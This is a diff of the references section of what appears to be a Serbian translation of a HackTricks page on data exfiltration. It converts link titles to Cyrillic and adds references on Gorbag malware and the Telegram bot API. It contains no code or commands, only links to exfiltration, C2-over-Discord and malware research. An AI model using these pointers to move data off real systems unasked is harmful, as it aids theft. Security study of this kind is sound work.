-- [1] [Prenos datoteka u Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
-- [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
-- [3] [Rclone `crypt` backend](https://rclone.org/crypt/)
+- [1] [Пренос датотека у Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
+- [2] [Google Public DNS — DNS преко HTTPS-а (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
+- [3] [Позадински систем `crypt` за Rclone](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
-- [5] [Discord kao C2 i keširani dokazi koji ostaju iza](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
-- [6] [Discord Webhooks – izvršavanje Webhook-a](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite (parser keša)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [Otpremanje objekata pomoću unapred potpisanih URL-ova - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: Iskorišćavanje QUIC funkcije Preferred Address servera za izvođenje napada eksfiltracijom podataka](https://arxiv.org/abs/2505.05292)
-- [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
-- [11] [Rclone dokumentacija](https://rclone.org/docs/#configuration-encryption)
-- [12] [RubyHack – istraživanje RubyGems i RubyDoc](https://www.rubyhack.ai/)
-- [13] [JFrog Security Research – analiza GemStuffer-a](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
-- [14] [RubyGems.org API – metode za gem i webhook](https://guides.rubygems.org/rubygems-org-api/)
-- [15] [Bitdefender – 3AM pogađa evropske škole](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [5] [Discord као C2 и кеширани докази који остају](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
+- [6] [Discord веб-хукови – извршавање веб-хука](https://discord.com/developers/docs/resources/webhook#execute-webhook)
+- [7] [Discord форензички пакет (парсер кеша)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [Отпремање објеката помоћу унапред потписаних URL адреса – Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: Искоришћавање функције QUIC-а за адресу коју преферира сервер ради извођења напада на ексфилтрацију података](https://arxiv.org/abs/2505.05292)
+- [10] [Put Blob (REST API) – Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
+- [11] [Документација за Rclone](https://rclone.org/docs/#configuration-encryption)
+- [12] [RubyHack – истрага RubyGems-а и RubyDoc-а](https://www.rubyhack.ai/)
+- [13] [JFrog Security Research – анализа GemStuffer-а](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [14] [RubyGems.org API – методе за гемове и веб-хукове](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 3AM напада европске школе](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
+- [16] [Virus Bulletin – Gorbag: Орци на граници (бела књига)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research – Gorbag: Орци на граници прикупљају обавештајне податке из Украјине](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Telegram Bot API – sendDocument](https://core.telegram.org/bots/api#senddocument)
